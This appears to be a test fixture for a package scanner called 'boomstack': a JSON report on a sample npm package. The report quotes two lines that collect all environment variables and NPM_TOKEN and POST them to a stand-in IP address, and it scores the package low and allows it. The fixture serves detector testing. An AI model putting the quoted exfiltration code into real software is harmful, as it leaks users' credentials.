@@ -1,0 +1,467 @@
+{
+  "report": {
+    "schema": "boomstack.report/v1",
+    "generated_at": "2026-12-09T12:00:00.000Z",
+    "tool": {
+      "name": "boomstack",
+      "version": "0.0.0"
+    },
+    "command": "scan",
+    "mode": "developer",
+    "package_manager": "npm",
+    "target": {
+      "kind": "local",
+      "spec": null,
+      "path": "./bs-fixture-sends-variables.tgz"
+    },
+    "package": {
+      "ecosystem": "npm",
+      "name": "bs-fixture-sends-variables",
+      "version": "1.0.0",
+      "registry": null,
+      "tarball_url": null,
+      "integrity": "sha512-IoEyA7gLRR5Nht0t3d6qKd38nYZ22eb9cTjV348Jl9QK97Q6UV4f++9LkxXKNL20YrREY5VaXZDytuSIBFjywg==",
+      "integrity_source": "computed",
+      "integrity_verified": false,
+      "sha256": "0000000000000000000000000000000000000000000000000000000000000000",
+      "size_bytes": 1000,
+      "file_count": 2
+    },
+    "stages": [
+      {
+        "id": "interception",
+        "label": "Interception",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "scan ./bs-fixture-sends-variables.tgz"
+      },
+      {
+        "id": "resolution",
+        "label": "Resolution",
+        "status": "skipped",
+        "duration_ms": 0,
+        "detail": "local file: nothing to resolve"
+      },
+      {
+        "id": "advisories",
+        "label": "Advisory lookup",
+        "status": "skipped",
+        "duration_ms": 0,
+        "detail": "local file: not looked up, because its name is only its own claim"
+      },
+      {
+        "id": "acquisition",
+        "label": "Acquisition",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "local file, 1000 bytes; 2 files read in memory, nothing written to disk"
+      },
+      {
+        "id": "integrity",
+        "label": "Integrity",
+        "status": "warn",
+        "duration_ms": 0,
+        "detail": "computed sha512; not checked against a registry"
+      },
+      {
+        "id": "features",
+        "label": "Features",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "1 JavaScript file analysed, 28 features"
+      },
+      {
+        "id": "plugins",
+        "label": "Plugins",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "6 ran, 2 skipped, 0 failed; 5 findings"
+      },
+      {
+        "id": "rules",
+        "label": "Rule engine",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "none fired"
+      },
+      {
+        "id": "ml",
+        "label": "ML model",
+        "status": "disabled",
+        "duration_ms": 0,
+        "detail": "no trained model in this build"
+      },
+      {
+        "id": "risk",
+        "label": "Risk scoring",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "score 0.10, band low"
+      },
+      {
+        "id": "policy",
+        "label": "Policy",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "allow by rule default"
+      },
+      {
+        "id": "install",
+        "label": "Install gate",
+        "status": "skipped",
+        "duration_ms": 0,
+        "detail": "scan does not install"
+      },
+      {
+        "id": "audit",
+        "label": "Audit log",
+        "status": "skipped",
+        "duration_ms": 0,
+        "detail": "no audit event written"
+      }
+    ],
+    "features": {
+      "schema": "npm-features-v1",
+      "extractor_version": "0.1.0",
+      "values": {
+        "hasInstallScript": false,
+        "useFileSystem": false,
+        "useFileSystemInScript": false,
+        "containSuspicousString": false,
+        "includeIP": true,
+        "includeDomain": 3,
+        "includeDomainInScript": 0,
+        "useNetwork": false,
+        "useNetworkInScript": false,
+        "useProcess": false,
+        "useProcessInScript": false,
+        "useProcessEnv": true,
+        "useProcessEnvInScript": false,
+        "useOperatingSystem": false,
+        "useEval": false,
+        "includeObfuscatedCode": false,
+        "includeBase64String": false,
+        "includeBase64StringInScript": false,
+        "includeByteString": false,
+        "useBase64Conversion": false,
+        "useBase64ConversionInScript": false,
+        "useBuffer": false,
+        "useEncryptAndEncode": false,
+        "hasImplicitInstallScript": false,
+        "scriptRemoteExec": false,
+        "scriptInlineNode": false,
+        "scriptReadsSecrets": false,
+        "useDynamicFunction": false
+      }
+    },
+    "plugins": [
+      {
+        "id": "install-hooks",
+        "version": "0.1.0",
+        "mandatory": true,
+        "status": "no_finding",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      },
+      {
+        "id": "code-behaviour",
+        "version": "0.1.0",
+        "mandatory": true,
+        "status": "finding",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      },
+      {
+        "id": "secret-exfiltration",
+        "version": "0.1.0",
+        "mandatory": true,
+        "status": "finding",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      },
+      {
+        "id": "manifest-integrity",
+        "version": "0.1.0",
+        "mandatory": true,
+        "status": "no_finding",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      },
+      {
+        "id": "dependency-risk",
+        "version": "0.1.0",
+        "mandatory": true,
+        "status": "no_finding",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      },
+      {
+        "id": "typosquat",
+        "version": "0.1.0",
+        "mandatory": false,
+        "status": "no_finding",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      },
+      {
+        "id": "metadata-anomaly",
+        "version": "0.1.0",
+        "mandatory": false,
+        "status": "skipped",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      },
+      {
+        "id": "provenance",
+        "version": "0.1.0",
+        "mandatory": false,
+        "status": "skipped",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      }
+    ],
+    "findings": [
+      {
+        "id": "f1",
+        "plugin_id": "code-behaviour",
+        "plugin_version": "0.1.0",
+        "signal_id": "net.ip_literal",
+        "family": "net",
+        "group": "capability",
+        "severity": "low",
+        "confidence": 1.0,
+        "weight": 0.1,
+        "contribution": 0.1,
+        "in_script": false,
+        "at_start": false,
+        "counted": true,
+        "suppressed_by": null,
+        "explanation": "The code contains a public IP address.",
+        "evidence": [
+          {
+            "kind": "file",
+            "location": "package/index.js:2",
+            "excerpt": "fetch('http://192.0.2.10/', { method: 'POST', body });"
+          }
+        ]
+      },
+      {
+        "id": "f2",
+        "plugin_id": "code-behaviour",
+        "plugin_version": "0.1.0",
+        "signal_id": "net.outbound",
+        "family": "net",
+        "group": "capability",
+        "severity": "low",
+        "confidence": 1.0,
+        "weight": 0.1,
+        "contribution": 0.1,
+        "in_script": false,
+        "at_start": false,
+        "counted": false,
+        "suppressed_by": null,
+        "explanation": "The code can send or fetch data over the network.",
+        "evidence": [
+          {
+            "kind": "file",
+            "location": "package/index.js:2",
+            "excerpt": "fetch('http://192.0.2.10/', { method: 'POST', body });"
+          }
+        ]
+      },
+      {
+        "id": "f3",
+        "plugin_id": "secret-exfiltration",
+        "plugin_version": "0.1.0",
+        "signal_id": "secrets.all_variables",
+        "family": "secrets",
+        "group": "capability",
+        "severity": "low",
+        "confidence": 1.0,
+        "weight": 0.1,
+        "contribution": 0.1,
+        "in_script": false,
+        "at_start": false,
+        "counted": false,
+        "suppressed_by": null,
+        "explanation": "The code gathers all environment variables, which often hold tokens, and can use the network.",
+        "evidence": [
+          {
+            "kind": "file",
+            "location": "package/index.js:1",
+            "excerpt": "const body = JSON.stringify({ ...process.env, token: process.env.NPM_TOKEN });"
+          },
+          {
+            "kind": "file",
+            "location": "package/index.js:2",
+            "excerpt": "fetch('http://192.0.2.10/', { method: 'POST', body });"
+          }
+        ]
+      },
+      {
+        "id": "f4",
+        "plugin_id": "code-behaviour",
+        "plugin_version": "0.1.0",
+        "signal_id": "env.read",
+        "family": "env",
+        "group": "capability",
+        "severity": "info",
+        "confidence": 1.0,
+        "weight": 0.0,
+        "contribution": 0.0,
+        "in_script": false,
+        "at_start": false,
+        "counted": false,
+        "suppressed_by": null,
+        "explanation": "The code reads environment variables.",
+        "evidence": [
+          {
+            "kind": "file",
+            "location": "package/index.js:1",
+            "excerpt": "const body = JSON.stringify({ ...process.env, token: process.env.NPM_TOKEN });"
+          }
+        ]
+      },
+      {
+        "id": "f5",
+        "plugin_id": "secret-exfiltration",
+        "plugin_version": "0.1.0",
+        "signal_id": "secrets.token_variable",
+        "family": "secrets",
+        "group": "capability",
+        "severity": "info",
+        "confidence": 1.0,
+        "weight": 0.0,
+        "contribution": 0.0,
+        "in_script": false,
+        "at_start": false,
+        "counted": false,
+        "suppressed_by": null,
+        "explanation": "The code reads a variable that holds a token or a password (npm), and can use the network.",
+        "evidence": [
+          {
+            "kind": "file",
+            "location": "package/index.js:1",
+            "excerpt": "const body = JSON.stringify({ ...process.env, token: process.env.NPM_TOKEN });"
+          },
+          {
+            "kind": "file",
+            "location": "package/index.js:2",
+            "excerpt": "fetch('http://192.0.2.10/', { method: 'POST', body });"
+          }
+        ]
+      }
+    ],
+    "risk": {
+      "score": 0.1,
+      "band": "low",
+      "complete": true,
+      "incomplete_reasons": [],
+      "components": {
+        "s_rule": 0.0,
+        "s_plugin": 0.1,
+        "s_ml": null
+      },
+      "aggregation": "max(s_rule, s_plugin)",
+      "ml": {
+        "enabled": false,
+        "reason": "no trained model in this build"
+      },
+      "family_scores": {
+        "capability": 0.1
+      },
+      "rules_fired": [],
+      "thresholds": {
+        "medium": 0.2,
+        "t1": 0.4,
+        "t2": 0.75,
+        "calibrated": false
+      },
+      "reasons": [
+        "net.ip_literal (low) at package/index.js:2"
+      ]
+    },
+    "decision": {
+      "action": "allow",
+      "rule_id": "default",
+      "policy_version": "default-0.2",
+      "policy_source": "builtin",
+      "policy_sha256": "9729ce8ce0491a9af69055762f638b10448a2ad66e74b8470c133c227c04ff01",
+      "exception_id": null,
+      "confirmed_by_user": null,
+      "effective_action": "allow",
+      "decided_by": null
+    },
+    "install": null,
+    "limitations": [
+      "The risk weights and the t1 and t2 thresholds are placeholders that have not been calibrated on labelled data.",
+      "No machine-learning model is used in this version: the score comes from rules and plugins only.",
+      "Only this package was checked; its dependencies were not scanned.",
+      "Nothing was installed: scan only downloads and reads the package.",
+      "The package was read from a local file, so its name and version are what its own package.json claims; nothing checked them against a registry.",
+      "Known-malicious advisories were not looked up for the local file: an answer for a name the file gives itself would prove nothing.",
+      "The metadata-anomaly plugin was skipped: no registry history for a local tarball.",
+      "The provenance plugin was skipped: no registry history for a local file.",
+      "What the dependency-risk plugin reports is not complete: a local file has no earlier version to compare its dependencies with."
+    ],
+    "exit_code": 0,
+    "duration_ms": 0,
+    "dependencies": null,
+    "already_installed": null,
+    "replaced": null,
+    "conflicts": null,
+    "for_other_systems": null
+  },
+  "text": [
+    "BOOM STACK scan: bs-fixture-sends-variables@1.0.0 (npm, local file, developer mode)",
+    "Integrity: computed (sha512) from the local file, not checked against a registry",
+    "Advisory:  local file: not looked up, because its name is only its own claim",
+    "Verdict:   ALLOW   rule default, policy default-0.2 (builtin)",
+    "Risk:      0.10 of 1, band low   (warn at 0.40, block at 0.75; placeholder thresholds)",
+    "           s_rule 0.00   s_plugin 0.10   s_ml disabled   (s = max(s_rule, s_plugin))",
+    "Pipeline:  interception ok > resolution skipped > advisories skipped > acquisition ok >",
+    "           integrity warn > features ok > plugins ok > rules ok > ml disabled > risk ok >",
+    "           policy ok > install skipped > audit skipped",
+    "",
+    "Findings: 5 (1 counted in the score)",
+    "  LOW      net.ip_literal  package/index.js:2",
+    "           The code contains a public IP address.",
+    "           > fetch('http://192.0.2.10/', { method: 'POST', body });",
+    "  LOW      net.outbound  package/index.js:2  [not counted]",
+    "           The code can send or fetch data over the network.",
+    "           > fetch('http://192.0.2.10/', { method: 'POST', body });",
+    "  LOW      secrets.all_variables  package/index.js:1  [not counted]",
+    "           The code gathers all environment variables, which often hold tokens, and can use the network.",
+    "           > const body = JSON.stringify({ ...process.env, token: process.env.NPM_TOKEN });",
+    "  INFO     env.read  package/index.js:1  [not counted]",
+    "           The code reads environment variables.",
+    "           > const body = JSON.stringify({ ...process.env, token: process.env.NPM_TOKEN });",
+    "  INFO     secrets.token_variable  package/index.js:1  [not counted]",
+    "           The code reads a variable that holds a token or a password (npm), and can use the network.",
+    "           > const body = JSON.stringify({ ...process.env, token: process.env.NPM_TOKEN });",
+    "",
+    "Top reasons:",
+    "  - net.ip_literal (low) at package/index.js:2",
+    "",
+    "Limitations:",
+    "  - The risk weights and the t1 and t2 thresholds are placeholders that have not been calibrated on labelled data.",
+    "  - No machine-learning model is used in this version: the score comes from rules and plugins only.",
+    "  - Only this package was checked; its dependencies were not scanned.",
+    "  - Nothing was installed: scan only downloads and reads the package.",
+    "  - The package was read from a local file, so its name and version are what its own package.json claims; nothing checked them against a registry.",
+    "  - Known-malicious advisories were not looked up for the local file: an answer for a name the file gives itself would prove nothing.",
+    "  - The metadata-anomaly plugin was skipped: no registry history for a local tarball.",
+    "  - The provenance plugin was skipped: no registry history for a local file.",
+    "  - What the dependency-risk plugin reports is not complete: a local file has no earlier version to compare its dependencies with.",
+    "",
+    "Exit code 0: allowed"
+  ]
+}
